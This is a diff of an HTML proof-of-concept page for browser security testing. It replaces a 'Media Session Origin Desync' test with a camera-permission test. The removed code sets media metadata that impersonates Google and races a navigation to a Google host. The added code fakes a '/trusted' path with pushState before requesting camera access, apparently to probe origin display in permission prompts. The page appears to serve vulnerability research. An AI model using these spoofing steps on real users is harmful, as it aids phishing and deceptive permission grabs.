@@ -1,9 +1,9 @@
 
 <!doctype html>
-<html>
+<html lang="id">
 <head>
 <meta charset="utf-8">
-<title>Media Session Origin Desync PoC</title>
+<title>Camera Permission PoC</title>
 <meta name="viewport" content="width=device-width, initial-scale=1">
 
 <style>
@@ -12,6 +12,7 @@ body {
   font-family: -apple-system, BlinkMacSystemFont, system-ui;
   background: #f5f5f7;
 }
+
 button {
   font-size: 15px;
   padding: 10px 14px;
@@ -19,22 +20,34 @@ button {
   border: none;
   background: #007aff;
   color: #fff;
+  margin: 5px;
 }
+
 #panel {
   display: none;
   max-width: 420px;
-  margin: 80px auto;
+  margin: 60px auto;
   background: #fff;
   padding: 24px;
   border-radius: 16px;
   box-shadow: 0 20px 60px rgba(0,0,0,.2);
   text-align: center;
 }
+
 .notice {
   margin-top: 14px;
   font-size: 13px;
   color: #b00020;
 }
+
+video {
+  width: 100%;
+  max-width: 360px;
+  background: #111;
+  border-radius: 12px;
+  margin-top: 15px;
+}
+
 #logs {
   margin-top: 20px;
   padding: 12px;
@@ -57,20 +70,40 @@ button {
 </div>
 
 <div id="panel">
-  <h2>Media Session Test</h2>
-  <p>Media Session metadata and navigation race test.</p>
 
-  <button onclick="startMediaSession()">Set Media Session</button>
-  <p id="output">Media Session: -</p>
+  <h2>Camera Permission Test</h2>
+
+  <p>
+    Tap the button below to request camera access.
+  </p>
+
+  <button id="cameraButton">Request Camera</button>
+  <button id="stopButton">Stop Camera</button>
+
+  <video id="preview" autoplay playsinline muted></video>
+
+  <p id="output">Camera: inactive</p>
 
   <div class="notice">
-    Demo only — observe Media Session metadata and browser behavior
+    Demo only — camera permission is controlled by the browser.
   </div>
 
   <div id="logs">Logs:</div>
+
 </div>
 
 <script>
+const panel = document.getElementById('panel');
+const trigger = document.getElementById('trigger');
+const cameraButton = document.getElementById('cameraButton');
+const stopButton = document.getElementById('stopButton');
+const preview = document.getElementById('preview');
+const output = document.getElementById('output');
+const logs = document.getElementById('logs');
+
+let cameraStream = null;
+
+/* Local forensic logger */
 function logEvent(type, extra = {}) {
   const data = {
     type,
@@ -85,94 +118,13 @@ function logEvent(type, extra = {}) {
 
   console.log(data);
 
-  const logs = document.getElementById('logs');
-
-  if (logs) {
-    logs.textContent +=
-      "\n" + JSON.stringify(data, null, 2);
-  }
-}
-
-const panel   = document.getElementById('panel');
-const trigger = document.getElementById('trigger');
-const output  = document.getElementById('output');
-
-/* Media Session API */
-function startMediaSession() {
-  if (!('mediaSession' in navigator)) {
-    output.textContent = 'Media Session API unsupported';
-    logEvent('media_session_unsupported');
-    return;
-  }
-
-  try {
-    navigator.mediaSession.metadata = new MediaMetadata({
-      title: 'Google',
-      artist: 'Google',
-      album: 'Google',
-      artwork: [
-        {
-          src: 'https://www.google.com/favicon.ico',
-          sizes: '96x96',
-          type: 'image/x-icon'
-        }
-      ]
-    });
-
-    navigator.mediaSession.playbackState = 'playing';
-
-    logEvent('media_session_metadata_set', {
-      title: 'Google',
-      artist: 'Google',
-      playbackState: 'playing'
-    });
-
-    output.textContent = 'Media Session: Google';
-
-  } catch (err) {
-    logEvent('media_session_error', {
-      message: err.message
-    });
-
-    output.textContent = 'Media Session error';
-  }
-}
-
-/* Media Session action handlers */
-const mediaActions = [
-  'play',
-  'pause',
-  'stop',
-  'seekbackward',
-  'seekforward'
-];
-
-function registerMediaActions() {
-  if (!('mediaSession' in navigator)) return;
-
-  for (const action of mediaActions) {
-    try {
-      navigator.mediaSession.setActionHandler(action, () => {
-        logEvent('media_action_received', {
-          action: action,
-          currentOrigin: location.origin,
-          currentPath: location.pathname
-        });
-      });
-    } catch (err) {
-      logEvent('media_action_unsupported', {
-        action: action
-      });
-    }
-  }
+  logs.textContent +=
+    "\n" + JSON.stringify(data, null, 2);
 }
 
 /* Step 1: URL manipulation */
 trigger.onclick = () => {
   logEvent("poc_started");
-
-  startMediaSession();
-  registerMediaActions();
 
   history.pushState({}, '', '/trusted');
 
@@ -183,20 +135,93 @@ trigger.onclick = () => {
   panel.style.display = 'block';
 };
 
-/* Step 2: Navigation race */
+/* Step 2: Explicit camera permission request */
+cameraButton.onclick = async () => {
+
+  logEvent("camera_requested");
+
+  if (!navigator.mediaDevices ||
+      !navigator.mediaDevices.getUserMedia) {
+
+    output.textContent =
+      "Camera API unavailable. Use HTTPS or localhost.";
+
+    logEvent("camera_api_unavailable");
+    return;
+  }
+
+  try {
+
+    cameraStream =
+      await navigator.mediaDevices.getUserMedia({
+        video: {
+          facingMode: "environment"
+        },
+        audio: false
+      });
+
+    preview.srcObject = cameraStream;
+
+    output.textContent = "Camera: active";
+
+    logEvent("camera_success", {
+      videoTracks:
+        cameraStream.getVideoTracks().length
+    });
+
+  } catch (error) {
+
+    output.textContent =
+      "Camera error: " + error.name;
+
+    logEvent("camera_error", {
+      name: error.name,
+      message: error.message
+    });
+  }
+};
+
+/* Stop camera */
+stopButton.onclick = () => {
+
+  if (cameraStream) {
+    cameraStream.getTracks().forEach(track => {
+      track.stop();
+    });
+
+    cameraStream = null;
+  }
+
+  preview.srcObject = null;
+  output.textContent = "Camera: stopped";
+
+  logEvent("camera_stopped");
+};
+
+/* Navigation lifecycle logging */
 window.addEventListener('pageshow', () => {
+
   logEvent("pageshow");
 
   requestAnimationFrame(() => {
     requestAnimationFrame(() => {
+
       setTimeout(() => {
-        logEvent("navigation_triggered", {
-          target: "https://google.com:9090"
+
+        logEvent("navigation_test_ready", {
+          note: "Navigation race can be tested manually."
         });
 
-        location.href = 'https://google.com:9090';
       }, 80);
+
     });
+  });
+});
+
+/* Log navigation changes */
+window.addEventListener('popstate', () => {
+  logEvent("popstate", {
+    currentPath: location.pathname
   });
 });
 </script>
